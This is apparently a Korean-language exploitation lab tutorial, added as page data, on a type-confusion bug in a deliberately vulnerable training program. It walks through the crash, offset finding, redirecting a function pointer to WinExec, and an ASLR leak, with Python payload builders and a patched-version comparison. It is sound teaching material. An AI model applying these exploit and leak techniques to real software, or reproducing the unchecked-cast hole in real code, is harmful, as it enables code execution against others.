+    q:"<code>text #0: hello</code> 와 <code>[print] hi there</code> 가 나왔나?", no:["<code>cannot open payload.bin</code> → CMD 의 현재 폴더가 type_confusion 폴더인지 확인한다.","@ 뒤의 주소는 실행할 때마다 다르다. 정상이다."],
+    why:"글(객체 0)은 글로 출력하고, 동작(객체 1)은 동작으로 실행했다. 종류가 맞으면 아무 문제가 없다." },
+  { w:"dbg", t:"x32dbg 로 열어 보기", d:"x32dbg 에서 <b>파일 → 열기</b> → <code>type_lab.exe</code>. CPU 창을 클릭하고 <kbd>Ctrl</kbd>+<kbd>G</kbd> → <code>cmd_run</code> → 확인.",
+    see:"<code>00401290</code> 근처로 이동한다. 아래로 내려가면 <code>call ecx</code> 줄이 하나 있다(도면 B-2 의 ③).", out:"004012DA | mov ecx,dword ptr ds:[eax+14]\n004012DD | call ecx",
+    q:"<code>call ecx</code> 를 찾았나?", no:["“잘못된 식” → pdb 를 못 읽은 것이다. <code>python lab.py check</code> 의 cmd_run 주소를 대신 입력한다."],
+    why:"<code>[eax+14]</code> 의 14 는 16진수 = 20. 객체의 +20 = <code>fn</code> 칸이다. 이 한 줄이 이 실습의 전부다." },
+]},
+{ id:"s1", no:"1", name:"크래시 재현", goal:"글 객체를 동작으로 실행시키면 내 글자가 EIP 가 되는 것을 본다.", steps:[
+  { w:"cmd", t:"혼동을 일으키는 문서 만들기", c:"python lab.py crash", src:["crash"],
+    see:"", out:"[+] payload.bin 생성: 49 바이트  (TEXT 'A'*40 을 동작으로 실행)\n    +0000  54 43 4C 31                      \"TCL1\"  파일 표시\n    +0004  54 28 | 41 41 41 41 41 41 41 41 .. TEXT   -> 객체 #0 (TextObj)\n    +002E  52 01 | 00                         객체 #0 를 동작으로 실행   <- 그런데 #0 는 TEXT 객체다 = 혼동",
+    why:"hello 와 다른 점은 마지막 레코드의 번호 하나다. “객체 1(동작)을 실행” 대신 “객체 0(글)을 실행”이라고 적었다." },
+  { w:"cmd", t:"디버거 없이 실행", c:"type_lab.exe",
+    see:"<code>done</code> 이 찍히지 않고 조용히 끝난다.", out:"obj #0 = TEXT   @ 005CD658\nrun #0",
+    q:"<code>run #0</code> 뒤에 아무것도 없이 끝났나?", no:["<code>done</code> 까지 나왔다 → payload.bin 이 hello 그대로다. 1-1 을 다시 한다."] },
+  { w:"dbg", t:"예외까지 실행", d:"x32dbg 에서 <kbd>Ctrl</kbd>+<kbd>F2</kbd>(재시작) → <kbd>F9</kbd> 를 상태줄에 <span class=\"mono\">First chance exception</span> 이 나올 때까지 누른다.",
+    see:"레지스터 창의 <b>EIP = 41414141</b>. CPU 창은 그 주소에 아무것도 없어서 비어 있거나 <code>???</code> 로 보인다.",
+    q:"EIP 가 41414141 인가?", no:["<code>004…</code> 나 <code>77…</code> 에서 멈췄다 → 시스템 중단점/진입점이다. <kbd>F9</kbd> 를 한 번 더.","프로그램이 그냥 끝났다 → payload.bin 이 crash 가 아니다. 1-1 → 재시작."],
+    why:"41 은 'A' 다. 프로그램이 “함수 주소”라고 믿고 호출한 값이 내가 쓴 글자 네 개였다." },
+  { w:"dbg", t:"누가 불렀는지 보기", d:"스택 창 맨 윗줄(= [esp])을 클릭하고 <kbd>Enter</kbd>. CPU 창이 그 주소로 이동한다. <b>바로 윗줄</b>을 본다.",
+    see:"스택 맨 윗줄 값은 <code>004012DF</code>(return to type_lab.cmd_run+4F). 그 바로 윗줄이 호출한 명령이다.", out:"004012D7 | mov eax,dword ptr ss:[ebp-4]      ; eax = 객체 주소\n004012DA | mov ecx,dword ptr ds:[eax+14]    ; ecx = 객체+20 의 4바이트\n004012DD | call ecx                         ; 그 값을 호출  <- 여기서 41414141 로\n004012DF | add esp,4                        ; 돌아올 자리",
+    q:"<code>call ecx</code> 가 보이나?", no:["다른 곳이 보인다 → 스택 창의 <b>맨 윗줄</b>을 골랐는지 확인한다."],
+    why:"<code>call</code> 은 돌아올 주소를 스택에 쌓고 점프한다. 그래서 죽은 직후 [esp] 를 보면 어느 call 이 보냈는지 알 수 있다." },
+  { w:"dbg", t:"객체 48바이트 보기", d:"덤프 창을 클릭하고 <kbd>Ctrl</kbd>+<kbd>G</kbd> → <code>[esp+4]-18</code> → 확인. 도착한 주소(= 객체 주소, 콘솔의 <code>obj #0 = TEXT @ …</code> 와 같은 값)를 기록표 ②에 적는다.",
+    see:"", out:"01 00 00 00 28 00 00 00 41 41 41 41 41 41 41 41  ....(...AAAAAAAA\n41 41 41 41 41 41 41 41 41 41 41 41 41 41 41 41  AAAAAAAAAAAAAAAA\n41 41 41 41 41 41 41 41 41 41 41 41 41 41 41 41  AAAAAAAAAAAAAAAA",
+    q:"첫 4바이트가 <code>01 00 00 00</code> 인가?", no:["전혀 다른 내용 → 덤프 창이 아니라 CPU 창에서 Ctrl+G 를 했다. 덤프 창을 먼저 클릭한다."],
+    why:"<code>01 00 00 00</code> = type 1 = TEXT. 그다음 <code>28 00 00 00</code> = len 40. 메모리는 “나는 글이다”라고 말하고 있는데 cmd_run 은 보지 않았다. 이것이 <b>type confusion</b> 이다. [esp+4] 는 객체+24(arg 칸)이므로 0x18 을 빼면 객체의 시작이다." },
+]},
+{ id:"s2", no:"2", name:"위치 찾기", goal:"글의 몇 번째 글자가 함수 주소가 되고, 몇 번째부터가 인자가 되는지 구한다.", steps:[
+  { w:"cmd", t:"패턴 문서 만들기", c:"python lab.py pattern", src:["pattern"],
+    see:"글 40바이트가 <code>Aa0Aa1Aa2…</code> 로 바뀐다. 어느 4글자를 잘라도 위치가 하나로 정해진다." },
+  { w:"dbg", t:"EIP 값 읽기", d:"<kbd>Ctrl</kbd>+<kbd>F2</kbd> → <kbd>F9</kbd> 로 예외까지. 레지스터 창의 EIP 값을 기록표 ①에 적는다.",
+    see:"<b>EIP = 41346141</b> (이 빌드의 값).",
+    q:"① 을 적었나?", no:["41414141 이다 → payload.bin 이 아직 crash 다. 2-1 → 재시작."] },
+  { w:"cmd", t:"위치 계산", c:"python lab.py offset {{eip}}", src:["offset"],
+    see:"", out:"[+] EIP 값 41346141 = 메모리 바이트 41 61 34 41 = 문자 'Aa4A'\n    글자 위치(OFFSET) = 12   <- 글의 12번째 글자부터 4바이트가 함수 주소로 쓰인다 (저장됨)\n    객체 안에서의 위치 = +8 (text 시작) + 12 = +20",
+    q:"OFFSET 이 나왔나?", no:["“패턴에 없는 값” → EIP 가 아니라 다른 레지스터를 읽었거나, 예외 전에 읽었다."],
+    why:"x86 은 작은 자리부터 저장한다(리틀엔디안). EIP 41346141 은 메모리에 <code>41 61 34 41</code> = 'Aa4A' 로 놓여 있다. +20 은 0-4 에서 본 <code>[eax+14]</code> 와 같은 숫자다." },
+  { w:"cmd", t:"검증용 문서 만들기", c:"python lab.py mark", src:["mark"],
+    see:"글 = <code>A×12 + BBBB + C×24</code>." },
+  { w:"dbg", t:"두 값 확인", d:"<kbd>Ctrl</kbd>+<kbd>F2</kbd> → <kbd>F9</kbd> 로 예외까지. 그다음 덤프 창을 클릭하고 <kbd>Ctrl</kbd>+<kbd>G</kbd> → <code>[esp+4]</code>.",
+    see:"<b>EIP = 42424242</b>(BBBB). 덤프 창에는 <code>43 43 43 43 …</code>(CCCC…)가 보인다.",
+    q:"EIP = 42424242 이고 [esp+4] 가 CCCC 를 가리키나?", no:["EIP 가 41414141/43434343 → OFFSET 이 4바이트 어긋났다. 2-2 부터 다시."],
+    why:"BBBB 자리 = 호출될 주소, 그 바로 뒤 = 함수가 받을 문자열. 이제 두 칸에 원하는 값을 넣기만 하면 된다." },
+]},
+{ id:"s3", no:"3", name:"주소 찾기", goal:"BBBB 자리에 넣을 주소를 정한다. 파일 형식으로는 고를 수 없는 함수 run_tool 이다.", steps:[
+  { w:"dbg", t:"run_tool 주소 찾기", d:"CPU 창을 클릭하고 <kbd>Ctrl</kbd>+<kbd>G</kbd> → <code>run_tool</code> → 확인. 도착한 줄(함수의 첫 줄)의 주소를 기록표 ③에 적는다.",
+    see:"", out:"004010A0 | 55                 | push ebp          <- 이 주소\n004010A1 | 8B EC              | mov ebp,esp\n…\n004010BA | FF 15 00 C0 45 00  | call dword ptr ds:[<&WinExec>]",
+    q:"③ 을 적었나?", no:["“잘못된 식” → <code>python lab.py check</code> 의 run_tool 주소로 이동해 모양이 같은지 확인한다."],
+    why:"정상 문서가 고를 수 있는 동작은 <code>g_actions</code> 표의 print, upper 뿐이다. run_tool 은 표에 없어서 파일로는 부를 방법이 없어야 한다. 그런데 fn 칸을 내가 채울 수 있으면 표는 의미가 없다." },
+  { w:"cmd", t:"주소 저장", c:"python lab.py set run {{run}}", src:["set"],
+    see:"", out:"    검사: 004010A0 는 run_tool 맞음\n== 저장된 값 (values.json) ==\n  OFFSET (fn 이 되는 글자 위치) : 12\n  run_tool 주소                 : 004010A0",
+    q:"“맞음” 인가?", no:["“run_tool 의 주소가 아니다” → 함수의 첫 줄이 아닌 다른 줄 주소를 적었거나 오타다."] },
+]},
+{ id:"s4", no:"4", name:"최종 실행", goal:"글자 12~15 에 run_tool 주소, 16~ 에 \"calc\" 를 넣는다.", steps:[
+  { w:"cmd", t:"최종 문서 만들기", c:"python lab.py exploit", src:["exploit"],
+    see:"", out:"    TEXT 레코드의 내용 21 바이트 = TextObj.text. 이것을 ActionObj 로 읽으면:\n    +00  41 41 41 41 41 41 41 41  AAAAAAAA  A * 12            ActionObj.name 뒷부분 (아무 값)\n    +08  41 41 41 41 A0 10 40 00  AAAA..@.  A.. + A0 10 40 00   ActionObj.fn  = 004010A0 (run_tool)\n    +16  63 61 6C 63 00           calc.     \"calc\" + 00        ActionObj.arg\n\n    결과: cmd_run 이  a->fn(a->arg)  =  run_tool(\"calc\")  를 호출한다.",
+    why:"주소 004010A0 은 <code>A0 10 40 00</code> 으로 뒤집어 넣는다. 00 바이트가 들어 있어도 괜찮다. 글 레코드는 길이를 따로 적는 형식이라 00 에서 끊기지 않는다." },
+  { w:"dbg", t:"run_tool 에서 멈추기", d:"<kbd>Ctrl</kbd>+<kbd>F2</kbd> → CPU 창에서 <kbd>Ctrl</kbd>+<kbd>G</kbd> → <code>run_tool</code> → <kbd>F2</kbd>(중단점) → <kbd>F9</kbd> 를 그 줄에서 멈출 때까지. 덤프 창에서 <kbd>Ctrl</kbd>+<kbd>G</kbd> → <code>[esp+4]</code>.",
+    see:"EIP = <span class=\"val\">{{run}}</span>. 스택 맨 윗줄 = <code>004012DF</code>(cmd_run 으로 복귀). 덤프 창 = <code>63 61 6C 63 00</code> (calc).",
+    q:"run_tool 에서 멈췄고 인자가 calc 인가?", no:["예외로 죽었다 → <code>python lab.py show</code> 로 두 값을 확인하고 4-1 을 다시 한다.","멈추지 않고 끝났다 → payload.bin 이 hello 다. 4-1 → 재시작."],
+    why:"예외는 한 번도 나지 않았다. 프로그램 입장에서는 평범한 함수 호출이다. 호출한 쪽도 정상 코드(cmd_run), 호출된 쪽도 정상 코드(run_tool)다." },
+  { w:"dbg", t:"계속 실행", d:"<kbd>F9</kbd>.",
+    see:"계산기가 뜬다. 프로그램은 run_tool 에서 돌아와 <code>done</code> 을 찍고 정상 종료한다(exit code 0)." },
+  { w:"cmd", t:"디버거 없이 확인", c:"type_lab.exe",
+    see:"계산기가 <b>한 번</b> 뜬다.", out:"obj #0 = TEXT   @ 006C7B78\nrun #0\n[tool] run: calc\ndone",
+    q:"계산기가 떴나?", no:["<code>python lab.py trace</code> 로 어느 장면에서 달라지는지 본다."],
+    why:"SEH 실습과 비교: 버퍼를 넘치게 쓰지 않았고, 셸코드가 없고(DEP 가 켜져 있어도 된다), 프로그램이 죽지도 않는다. 스택 쿠키(GS)도 상관없다. 덮어쓴 것이 없기 때문이다. <code>python lab.py exploit notepad</code> 처럼 다른 명령도 넣을 수 있다." },
+]},
+{ id:"s5", no:"5", name:"패치 비교", goal:"고친 버전에 같은 파일을 넣어 보고, 무엇이 추가됐는지 확인한다.", steps:[
+  { w:"cmd", t:"같은 파일을 두 버전에", c:"python lab.py fixed", src:["patch"],
+    see:"", out:"== 취약 버전  type_lab.exe ==\n    obj #0 = TEXT   @ 006C7B78\n    run #0\n    [tool] run: calc\n    done\n    -> exit code = 00000000\n\n== 패치 버전  type_lab_fixed.exe ==\n    obj #0 = TEXT   @ 0062E670\n    object #0 is not an action (type=1), skipped\n    done\n    -> exit code = 00000000",
+    q:"패치 버전이 <code>not an action</code> 으로 건너뛰었나?", no:["type_lab_fixed.exe 가 없다 → build.bat 을 다시 실행한다."] },
+  { w:"dbg", t:"패치를 어셈블리로 보기", d:"x32dbg 에서 <code>type_lab_fixed.exe</code> 를 열고 <kbd>Ctrl</kbd>+<kbd>G</kbd> → <code>cmd_run</code>. 취약 버전에 없던 비교문을 찾는다.",
+    see:"", out:"004012BF | mov ecx,dword ptr ss:[ebp-4]     ; ecx = 객체 주소\n004012C2 | cmp dword ptr ds:[ecx],2        ; 객체의 type 이 2(ACTION)인가?   <- 추가된 줄\n004012C5 | je  4012E0                       ; 맞으면 계속, 아니면 오류 메시지 후 return",
+    q:"<code>cmp dword ptr [ecx],2</code> 가 보이나?", no:["안 보인다 → type_lab.exe 를 연 것이다. 제목줄의 파일 이름을 확인한다."],
+    why:"type confusion 패치는 대개 이런 모양이다. 객체를 쓰기 직전에 종류 필드를 상수와 비교하는 <code>cmp</code> + 분기 하나. 패치 전후 바이너리를 비교(패치 디핑)할 때 “새로 생긴 비교문”을 찾는 이유다." },
+]},
+{ id:"s6", no:"6", name:"보너스: ASLR", goal:"반대 방향 혼동(동작을 글로 읽기)으로 주소를 알아내, ASLR 을 켠 exe 에서도 성공시킨다.", steps:[
+  { w:"cmd", t:"ASLR 이 켜진 exe 에 지금 파일 넣어 보기", c:"type_lab_aslr.exe",
+    see:"계산기가 뜨지 않고 <code>run #0</code> 뒤에 죽는다. 이 exe 는 004010A0 에 run_tool 이 없다.", out:"obj #0 = TEXT   @ 01049320\nrun #0",
+    why:"ASLR 은 exe 가 올라가는 위치를 부팅할 때마다 바꾼다. 함수들 사이의 간격은 그대로지만 시작 주소를 모르면 fn 칸에 넣을 값을 정할 수 없다." },
+  { w:"cmd", t:"동작 객체를 글로 출력시키기", c:"python lab.py leak", src:["leak"],
+    see:"", out:"    type_lab_aslr.exe 가 'text #0: ' 뒤에 내보낸 40바이트 (= 객체의 +8 ~ +47):\n    +00  74 00 00 00 00 00 00 00  t.......  ActionObj.name[4..]  (\"print\" 의 뒷부분)\n    +08  00 00 00 00 00 10 C0 00  ........  name 나머지 4바이트 + fn 4바이트  <- 함수 주소\n    +16  68 69 00 00 00 00 00 00  hi......  ActionObj.arg  (\"hi\")\n\n[+] 12~15번째 바이트 00 10 C0 00 -> 뒤집으면 00C01000 = 실행 중인 act_print 의 주소",
+    q:"act_print 주소가 나왔나? (값은 PC 마다, 부팅마다 다르다)", no:["“찾지 못했다” → type_lab_aslr.exe 가 없다. build.bat 을 다시 실행한다."],
+    why:"같은 버그의 반대 방향이다. <code>cmd_print</code> 가 ActionObj 를 TextObj 로 읽으면 fn 칸이 “글의 12~15번째 글자”가 되어 화면에 나온다. 공정 2에서 구한 바로 그 위치다." },
+  { w:"cmd", t:"누출한 주소로 최종 문서 만들고 실행", c:"python lab.py exploit --aslr\ntype_lab_aslr.exe",
+    see:"계산기가 뜬다.", out:"[+] 누출: 지금 type_lab_aslr.exe 안의 act_print = 00C01000\n    run_tool 은 act_print 에서 항상 +160 (0xA0) 떨어져 있다 -> run_tool = 00C010A0\n…\nobj #0 = TEXT   @ 01049320\nrun #0\n[tool] run: calc\ndone",
+    q:"계산기가 떴나?", no:["재부팅했다면 주소가 바뀌었다. <code>python lab.py exploit --aslr</code> 부터 다시 한다."],
+    why:"type confusion 하나로 “쓰기 방향”은 실행 흐름 장악, “읽기 방향”은 정보 누출이 된다. 실제 공격에서도 누출로 ASLR 을 먼저 풀고 같은 종류의 버그로 실행 흐름을 가져가는 순서가 흔하다." },
+  { w:"cmd", t:"(선택) 처음부터 다시 연습하기", c:"python lab.py reset", src:["values"],
+    see:"values.json 이 지워진다. 이 페이지의 체크와 기록표는 맨 위 <b>체크·기록 초기화</b> 버튼으로 지운다. 이 실습은 Windows 설정을 바꾸지 않았으므로 되돌릴 것이 없다." },
+]},
+];
+
+// ---------- 소스 발췌 (lab.py / type_lab.c 에서 그대로 가져온 것) ----------
+// cut:true 는 오류 처리·안내 출력 등을 생략했다는 뜻이다.
+const SRC = {
+c: { parts:[
+ [String.raw`TextObj`, "글 객체. type, 글자 수, 글자 40바이트. 합쳐서 48바이트"],
+ [String.raw`ActionObj`, "동작 객체. type, 이름 16바이트, <b>함수 주소 fn</b>, 인자 24바이트. 역시 48바이트"],
+ [String.raw`g_objs[]`, "만든 객체의 주소를 종류 구분 없이 모아 두는 표. <code>void*</code> 라서 종류 정보가 없다"],
+ [String.raw`g_actions[]`, "파일로 고를 수 있는 동작 두 개. run_tool 은 여기에 없다"],
+ [String.raw`new_text()`, "'T' 레코드 처리. 길이를 검사하고 글자를 text 칸에 복사한다"],
+ [String.raw`new_action()`, "'A' 레코드 처리. fn 은 파일이 아니라 g_actions 표에서 가져온다"],
+ [String.raw`(ActionObj*)g_objs[idx]`, "<b>버그</b>. 그 객체가 ActionObj 라고 가정한다. type 을 보지 않는다"],
+ [String.raw`a->fn(a->arg)`, "객체+20 의 값을 호출하고 객체+24 의 주소를 인자로 넘긴다"],
+ [String.raw`#ifdef PATCHED`, "패치 버전에만 들어가는 type 검사. 공정 5에서 본다"],
+],
+  file:"type_lab.c", fn:"구조체 · new_text() · new_action() · cmd_run()", label:"실습 대상 프로그램", cut:true, code:String.raw`#define T_TEXT   1
+#define T_ACTION 2
+
+typedef struct {            // 48바이트
+    unsigned type;          // +0   T_TEXT
+    unsigned len;           // +4   글자 수
+    char     text[40];      // +8   파일에서 온 바이트 그대로
+} TextObj;
+
+typedef void (*ActionFn)(const char* arg);
+
+typedef struct {            // 48바이트
+    unsigned type;          // +0   T_ACTION
+    char     name[16];      // +4   동작 이름
+    ActionFn fn;            // +20  호출할 함수. 프로그램이 채운다 (파일에서 오지 않는다)
+    char     arg[24];       // +24  함수에 넘길 문자열
+} ActionObj;
+
+static void* g_objs[MAX_OBJ];   // 종류와 상관없이 포인터만 모아 둔다
+
+static const struct { const char* name; ActionFn fn; } g_actions[] = {
+    { "print", act_print },
+    { "upper", act_upper },
+};
+
+// 개발자용 기능. g_actions 표에 없으므로 파일 형식으로는 고를 수 없다
+void run_tool(const char* cmd) {
+    printf("[tool] run: %s\n", cmd);
+    WinExec(cmd, SW_SHOW);
+}
+
+static void new_text(const unsigned char* body, unsigned n) {
+    TextObj* t;
+    if (n > sizeof t->text) { printf("text too long (%u)\n", n); return; }   // 길이 검사는 있다
+    t = (TextObj*)calloc(1, sizeof *t);
+    t->type = T_TEXT;
+    t->len = n;
+    memcpy(t->text, body, n);
+    add_obj(t, "TEXT");
+}
+
+static void new_action(const unsigned char* body, unsigned n) {
+    ...
+    a->type = T_ACTION;
+    strcpy(a->name, g_actions[body[0]].name);
+    a->fn = g_actions[body[0]].fn;          // 함수 주소는 표에서만 온다
+    memcpy(a->arg, body + 1, n - 1);
+    add_obj(a, "ACTION");
+}
+
+static void cmd_run(unsigned idx) {
+    ActionObj* a;
+    if (idx >= g_count) { printf("no object #%u\n", idx); return; }          // 번호 검사는 있다
+    a = (ActionObj*)g_objs[idx];            // 버그: 이 객체가 정말 ActionObj 인지 확인하지 않는다
+#ifdef PATCHED
+    if (a->type != T_ACTION) { printf("object #%u is not an action (type=%u), skipped\n", idx, a->type); return; }
+#endif
+    printf("run #%u\n", idx);
+    a->fn(a->arg);                          // TextObj 였다면 fn 과 arg 는 글자들이다
+}`, pts:[
+ "길이 검사(<code>n &gt; sizeof t-&gt;text</code>)와 번호 검사(<code>idx &gt;= g_count</code>)는 모두 있다. 메모리를 넘치게 쓰는 곳은 없다.",
+ "C 의 캐스트 <code>(ActionObj*)</code> 는 아무 검사도 하지 않는다. “이 주소를 ActionObj 설계도로 읽겠다”는 선언일 뿐이다.",
+ "두 구조체를 나란히 놓고 +20, +24 에 무엇이 오는지 본다(도면 B-1)."] },
+fmt: { parts:[
+ [String.raw`rec(kind, body)`, "레코드 하나를 만든다: 종류 글자 1바이트 + 길이 1바이트 + 내용"],
+ [String.raw`doc(*records)`, "맨 앞에 \"TCL1\" 을 붙이고 레코드들을 이어 붙인다"],
+ [String.raw`text / action / run / show`, "레코드 종류별 도우미. 'T', 'A', 'R', 'P'"],
+],
+  file:"lab.py", fn:"rec() · doc() · text() · action() · run() · show()", code:String.raw`def rec(kind, body):
+    """레코드 하나 = [종류 1바이트][길이 1바이트][내용]"""
+    return kind.encode() + bytes([len(body)]) + body
+
+def doc(*records):
+    return b"TCL1" + b"".join(records)
+
+def text(body):
+    return rec("T", body)
+
+def action(action_id, arg):
+    return rec("A", bytes([action_id]) + arg)
+
+def run(index):
+    return rec("R", bytes([index]))
+
+def show(index):
+    return rec("P", bytes([index]))`, pts:[
+ "객체 번호는 만들어진 순서다. 첫 'T' 나 'A' 가 객체 0, 그다음이 객체 1.",
+ "<code>python lab.py dump</code> 로 payload.bin 을 이 형식대로 풀어 볼 수 있다."] },
+hello: { parts:[
+ [String.raw`text(b"hello")`, "객체 0 = 글"],
+ [String.raw`action(0, b"hi there")`, "객체 1 = 동작. 0번 동작(print), 인자 \"hi there\""],
+ [String.raw`show(0)`, "객체 0 을 글로 출력 → 종류가 맞다"],
+ [String.raw`run(1)`, "객체 1 을 동작으로 실행 → 종류가 맞다"],
+],
+  file:"lab.py", fn:"cmd_hello()", code:String.raw`def cmd_hello(args):
+    data = doc(text(b"hello"), action(0, b"hi there"), show(0), run(1))
+    write_payload(data, "정상 문서: 글은 글로, 동작은 동작으로")`, pts:[
+ "이 문서의 <code>run(1)</code> 을 <code>run(0)</code> 으로 바꾸면 그것이 공정 1의 crash 다."] },
+crash: { parts:[
+ [String.raw`text(b"A" * TEXT_MAX)`, "객체 0 = 글. 'A' 40개 (허용되는 최대 길이)"],
+ [String.raw`run(0)`, "객체 0 을 동작으로 실행하라는 레코드. 객체 0 은 글이다"],
+],
+  file:"lab.py", fn:"cmd_crash()", code:String.raw`TEXT_MAX = 40
+
+def cmd_crash(args):
+    write_payload(doc(text(b"A" * TEXT_MAX), run(0)), "TEXT 'A'*40 을 동작으로 실행")`, pts:[
+ "파일 전체가 49바이트다. 형식을 어긴 곳이 없다. 길이도 번호도 범위 안이다."] },
+pattern: { parts:[
+ [String.raw`pattern(n)`, "Aa0Aa1Aa2… 를 n 글자 만든다. 대문자·소문자·숫자 3글자 묶음이 겹치지 않는다"],
+ [String.raw`text(pattern(TEXT_MAX).encode())`, "그 패턴 40글자를 글 객체에 넣는다"],
+],
+  file:"lab.py", fn:"pattern() · cmd_pattern()", code:String.raw`def pattern(n):
+    out = []
+    for a in string.ascii_uppercase:
+        for b in string.ascii_lowercase:
+            for c in string.digits:
+                out.append(a + b + c)
+                if len(out) * 3 >= n:
+                    return "".join(out)[:n]
+    return "".join(out)[:n]
+
+def cmd_pattern(args):
+    write_payload(doc(text(pattern(TEXT_MAX).encode()), run(0)), "TEXT 패턴 Aa0Aa1Aa2... 을 동작으로 실행")`, pts:[
+ "SEH 실습과 같은 패턴이다. 이번에는 스택이 아니라 힙의 객체 안에 놓인다."] },
+offset: { parts:[
+ [String.raw`struct.pack("<I", val)`, "EIP 값을 메모리에 놓인 순서의 4바이트로 되돌린다 (리틀엔디안)"],
+ [String.raw`pattern(TEXT_MAX).find(needle)`, "그 4글자가 패턴의 몇 번째에 있는지 찾는다"],
+ [String.raw`v["offset"] = pos`, "그 위치를 values.json 에 저장한다"],
+],
+  file:"lab.py", fn:"cmd_offset()", cut:true, code:String.raw`def cmd_offset(args):
+    val = parse_hex(args[0])
+    raw = struct.pack("<I", val)
+    needle = raw.decode("ascii")
+    pos = pattern(TEXT_MAX).find(needle)
+    v = load_values()
+    v["offset"] = pos
+    save_values(v)`, pts:[
+ "41346141 → <code>41 61 34 41</code> → 'Aa4A' → 패턴의 12번째.",
+ "text 칸이 객체의 +8 에서 시작하므로 객체 안에서는 +20 이다."] },
+mark: { parts:[
+ [String.raw`b"A" * off`, "fn 칸 앞까지 채우기"],
+ [String.raw`b"BBBB"`, "fn 칸에 들어갈 4바이트 → EIP 가 42424242 가 되어야 한다"],
+ [String.raw`b"C" * (TEXT_MAX - off - 4)`, "arg 칸 → 인자가 가리키는 곳이 CCCC… 여야 한다"],
+],
+  file:"lab.py", fn:"cmd_mark()", code:String.raw`def cmd_mark(args):
+    v = load_values()
+    off = need(v, "offset", "python lab.py offset <EIP 값>")
+    body = b"A" * off + b"BBBB" + b"C" * (TEXT_MAX - off - 4)
+    write_payload(doc(text(body), run(0)), "A*%d + BBBB + C*%d" % (off, TEXT_MAX - off - 4))`, pts:[
+ "값을 넣기 전에 “어느 칸이 어디로 가는지”를 구별되는 글자로 먼저 확인하는 단계다."] },
+set: { parts:[
+ [String.raw`symbols(EXE)`, "링커가 만든 type_lab.map 에서 함수 이름과 주소를 읽는다"],
+ [String.raw`sym["run_tool"] != val`, "입력한 주소가 run_tool 의 첫 줄이 아니면 저장하지 않는다"],
+],
+  file:"lab.py", fn:"symbols() · cmd_set()", cut:true, code:String.raw`def symbols(exe):
+    """링커가 만든 .map 파일에서 함수 주소를 읽는다. {이름: 주소}"""
+    path = os.path.splitext(exe)[0] + ".map"
+    out = {}
+    with open(path, "r", errors="replace") as f:
+        for line in f:
+            m = re.match(r"\s*[0-9a-fA-F]{4}:[0-9a-fA-F]{8}\s+_(\w+)\s+([0-9a-fA-F]{8})\s+f\s", line)
+            if m and m.group(1) not in out:
+                out[m.group(1)] = int(m.group(2), 16)
+    return out
+
+def cmd_set(args):
+    val = parse_hex(args[1])
+    sym = symbols(EXE)
+    if sym.get("run_tool") is not None and sym["run_tool"] != val:
+        print("[!] %08X 는 run_tool 의 주소가 아니다. 저장하지 않았다." % val)
+        sys.exit(1)
+    v["run"] = val
+    save_values(v)`, pts:[
+ "<code>build.bat</code> 의 <code>/MAP</code> 옵션이 .map 파일을 만든다. x32dbg 가 pdb 에서 읽는 것과 같은 정보다."] },
+exploit: { parts:[
+ [String.raw`b"A" * off`, "글자 0~11. ActionObj 로 보면 name 의 뒷부분. 아무 값이나 된다"],
+ [String.raw`struct.pack("<I", addr)`, "글자 12~15 = fn 칸. run_tool 주소를 뒤집은 4바이트"],
+ [String.raw`cmd.encode() + b"\0"`, "글자 16~ = arg 칸. 실행할 명령 + 문자열 끝 00"],
+ [String.raw`doc(text(body), run(0))`, "그 글을 객체 0 으로 만들고, 객체 0 을 동작으로 실행"],
+],
+  file:"lab.py", fn:"build_exploit() · cmd_exploit()", cut:true, code:String.raw`def build_exploit(off, addr, cmd):
+    """TextObj 의 글자들을 ActionObj 로 읽었을 때 fn = addr, arg = cmd 가 되게 만든다"""
+    arg = cmd.encode() + b"\0"
+    body = b"A" * off + struct.pack("<I", addr) + arg
+    return body
+
+def cmd_exploit(args):
+    cmd = args[0] if args else "calc"
+    v = load_values()
+    off = need(v, "offset", "python lab.py offset <EIP 값>")
+    addr = need(v, "run", "python lab.py set run <주소>")
+    body = build_exploit(off, addr, cmd)
+    write_payload(doc(text(body), run(0)), "최종 익스플로잇")`, pts:[
+ "전체가 30바이트다. 기계어는 한 바이트도 없다. 주소 하나와 문자열 하나뿐이다.",
+ "run_tool 이 받는 인자는 원래 <code>a-&gt;arg</code>, 즉 객체+24 다. 그 자리에 내 글자 16번째부터가 있다."] },
+patch: { parts:[
+ [String.raw`a->type != T_ACTION`, "객체의 첫 4바이트(종류)를 확인한다. 글 객체는 1 이므로 걸린다"],
+ [String.raw`return;`, "종류가 다르면 fn 을 읽지도 호출하지도 않고 끝낸다"],
+ [String.raw`t->type != T_TEXT`, "cmd_print 쪽의 같은 검사. 공정 6의 누출을 막는다"],
+],
+  file:"type_lab.c", fn:"cmd_run() · cmd_print() 의 PATCHED 부분", code:String.raw`static void cmd_run(unsigned idx) {
+    ...
+    a = (ActionObj*)g_objs[idx];
+#ifdef PATCHED
+    if (a->type != T_ACTION) { printf("object #%u is not an action (type=%u), skipped\n", idx, a->type); return; }
+#endif
+    printf("run #%u\n", idx);
+    a->fn(a->arg);
+}
+
+static void cmd_print(unsigned idx) {
+    ...
+    t = (TextObj*)g_objs[idx];
+#ifdef PATCHED
+    if (t->type != T_TEXT) { printf("object #%u is not a text (type=%u), skipped\n", idx, t->type); return; }
+#endif
+    ...
+}`, pts:[
+ "<code>build.bat</code> 이 같은 소스를 <code>/DPATCHED</code> 로 한 번 더 빌드한 것이 type_lab_fixed.exe 다.",
+ "고친 곳은 두 줄이다. 객체를 종류별로 쓰는 <b>모든</b> 곳에 검사가 있어야 한다. 한 곳만 고치면 다른 쪽이 남는다."] },
+leak: { parts:[
+ [String.raw`doc(action(0, b"hi"), show(0))`, "객체 0 = 동작. 그리고 객체 0 을 <b>글로 출력</b>하라고 한다"],
+ [String.raw`out.find(b"text #0: ")`, "프로그램 출력에서 글이 시작되는 곳을 찾는다"],
+ [String.raw`struct.unpack_from("<I", shown, FN_OFF - TEXT_OFF)`, "출력된 40바이트의 12번째부터 4바이트 = fn 칸 = act_print 의 실제 주소"],
+ [String.raw`got + delta`, "run_tool 은 act_print 에서 항상 같은 거리만큼 떨어져 있다"],
+],
+  file:"lab.py", fn:"leak() · leak_run_tool()", cut:true, code:String.raw`TEXT_OFF = 8          # TextObj.text
+FN_OFF = 20           # ActionObj.fn
+
+def leak(exe):
+    """ACTION 객체를 'P'(글로 출력)시켜 fn 필드를 읽는다"""
+    data = doc(action(0, b"hi"), show(0))
+    ...
+    out, _ = run_exe(exe, path)
+    mark = b"text #0: "
+    pos = out.find(mark)
